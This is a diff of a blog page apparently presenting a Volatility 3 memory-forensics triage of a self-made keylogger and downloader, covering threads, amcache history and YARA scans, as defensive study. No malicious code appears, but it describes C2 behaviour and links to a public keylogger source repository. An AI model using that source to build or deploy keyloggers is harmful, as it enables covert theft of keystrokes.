-<h3>2.5. threads</h3>
+<h3 id="25-threads">2.5. threads</h3>
 <p>PID 5740 should have a thread that starts at <code>0x7ff7b13115a1</code>. If we try the <em>windows.threads</em> plugin:</p>
 <pre><code class="language-sh">$ vol -f keylogger_captured.raw -r csv windows.threads &gt; threads.csv
 $ csvtool readable threads.csv | grep -e &quot;5740&quot; -e &quot;TID&quot;
@@ -244,9 +245,9 @@ TreeDepth Offset         PID  TID  StartAddress   StartPath                     
 [REMOVED]
 </code></pre>
 <p>The first thread starts at <code>0x7ff7b1311410</code> which should be the address of the entry point. You can confirm this by looking at the <code>AddressOfEntryPoint</code> member of the <code>_IMAGE_OPTIONAL_HEADER64</code></p>
-<p><img src="keylogger-memory-triage/5740_AddressOfEntryPoint.png" alt="5740_AddressOfEntryPoint" /></p>
+<p><img src="keylogger-memory-triage/5740_AddressOfEntryPoint.webp" alt="5740_AddressOfEntryPoint" width="551" height="19" loading="lazy" decoding="async" /></p>
 <p>The second thread starts at <code>0x7ff7b13115a1</code> which is the address of the function that connects to the C2 server and sends data.</p>
-<h3>2.6. process history</h3>
+<h3 id="26-process-history">2.6. process history</h3>
 <pre><code class="language-sh">$ vol -f keylogger_captured.raw -r csv windows.registry.amcache &gt; amcache.csv
 $ csvtool col 2,3,5,6,7,8,9 amcache.csv | csvtool readable - | grep -F -e &quot;SHA1&quot; -e &quot;Defender&quot; -e &quot;downloader.exe&quot;
 EntryType Path                                                                                                                                                                  LastModifyTime                 LastModifyTime2 InstallTime CompileTime SHA1
@@ -263,7 +264,7 @@ Last Write Time                Type  Name                                       
 2026-04-08 06:06:25.000000 UTC Value C:\\Users\\User\\Downloads\\malware_downloader.exe                                                            N/A 1     0           0:00:00.610000 2026-04-08 06:06:16.000000 UTC
 </code></pre>
 <p>The parent process did exist and was run at <code>2026-04-08 06:06:16.000000 UTC</code>. It only ran once and for a very short time.</p>
-<h3>2.7. memory</h3>
+<h3 id="27-memory">2.7. memory</h3>
 <p>In <code>_EPROCESS.ImageFileName</code> is a 15 byte array containing the image file name. Because it can only contain 14 bytes of the name (1 byte is reserved for the null terminator), we should be able to find the <code>_EPROCESS</code> structure for <em>malware_downloader.exe</em> if it still exists in memory.</p>
 <pre><code class="language-sh">$ vol -f keylogger_captured.raw yarascan.YaraScan --yara-string &quot;{ 6d 61 6c 77 61 72 65 5f 64 6f 77 6e 6c 6f 00 }&quot; --max-size 4435369676Volatility 3 Framework 2.27.0
 Progress:  100.00               PDB scanning finished
@@ -306,14 +307,14 @@ Offset  Rule    Component       Value
 [REMOVED]
 </code></pre>
 <p>Unfortunately, after terminating, most of the data seems to have been cleaned up. I could not find any useful data from the data structure.</p>
-<h2>3. conclusion</h2>
+<h2 id="3-conclusion">3. conclusion</h2>
 <p>Using a simple keylogger and downloader, I created artifacts and analyzed the memory dump using <em>Volatility</em>.</p>
 <p>The keylogger and downloader used in this scenario can be found in the references below.</p>
-<h2>references</h2>
+<h2 id="references">references</h2>
 <p>[1] MicrosoftDocs/cpp-docs/docs/c-runtime-library/reference/remove-wremove.md, 2026/04/08, https://github.com/MicrosoftDocs/cpp-docs/blob/main/docs/c-runtime-library/reference/remove-wremove.md<br />
 [2] SetWindowsHookExA function (winuser.h), 2026/04/08, https://learn.microsoft.com/en-us/windows/win32/api/winuser/nf-winuser-setwindowshookexa<br />
 [3] HOOKPROC callback function (winuser.h), 2026/04/08, https://learn.microsoft.com/en-us/windows/win32/api/winuser/nc-winuser-hookproc<br />
-[4] LowLevelKeyboardProc funcion, 2026/04/08, https://learn.microsoft.com/en-us/windows/win32/winmsg/lowlevelkeyboardproc<br />
+[4] LowLevelKeyboardProc function, 2026/04/08, https://learn.microsoft.com/en-us/windows/win32/winmsg/lowlevelkeyboardproc<br />
 [5] (DeceptiveRat, 2025/05/08) DeceptiveRat/malware-dev/windows-simple_keylogger, 2026/04/08, https://github.com/DeceptiveRat/malware-dev/tree/main/windows-simple_keylogger</p>
 
         </div>
